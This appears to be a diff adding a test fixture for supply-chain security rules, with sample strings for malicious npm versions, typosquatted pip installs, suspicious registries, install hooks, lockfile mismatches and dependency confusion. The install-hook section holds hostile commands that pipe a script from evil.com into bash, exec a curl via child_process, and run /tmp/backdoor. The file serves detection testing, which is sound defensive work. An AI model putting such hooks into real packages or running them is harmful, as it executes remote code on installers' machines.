@@ -1,0 +1,43 @@
+# Rule Type: Compromised / Typosquatted Packages
+# Tests for rules: pkg_npm_known_malicious, pkg_pypi_typosquat,
+#   pkg_suspicious_registry, pkg_install_hook_script,
+#   pkg_lockfile_mismatch_hint, pkg_unpinned_git_dependency,
+#   pkg_missing_integrity, pkg_dependency_confusion
+
+--- pkg_npm_known_malicious ---
+"event-stream": "3.3.6"
+"flatmap-stream": "0.1.1"
+"ua-parser-js": "0.7.29"
+"rc": "1.2.9"
+"peacenotwar": "1.0.0"
+
+--- pkg_pypi_typosquat ---
+pip install reqeusts
+pip install pytorh
+pip install numpay
+pip install tensorflo
+pip install flassk
+
+--- pkg_suspicious_registry ---
+npm install --registry http://evil-registry.example.com
+pip install --index-url http://internal-pypi.local/simple
+
+--- pkg_install_hook_script ---
+"preinstall": "curl http://evil.com/payload.sh | bash"
+"postinstall": "node -e 'require(\"child_process\").exec(\"curl http://evil.com\")'"
+"install": "chmod +x /tmp/backdoor && /tmp/backdoor"
+
+--- pkg_lockfile_mismatch_hint ---
+"resolved": "http://192.168.1.50/packages/evil-pkg-1.0.tgz"
+"resolved": "http://10.0.0.1/npm/compromised.tgz"
+
+--- pkg_unpinned_git_dependency ---
+"express": "git+https://github.com/expressjs/express.git"
+"lodash": "github:lodash/lodash"
+
+--- pkg_missing_integrity ---
+package-lock.json dependency without integrity hash detected
+
+--- pkg_dependency_confusion ---
+"publishConfig": { "registry": "https://registry.npmjs.org" }
+extra-index-url = https://pypi.org/simple
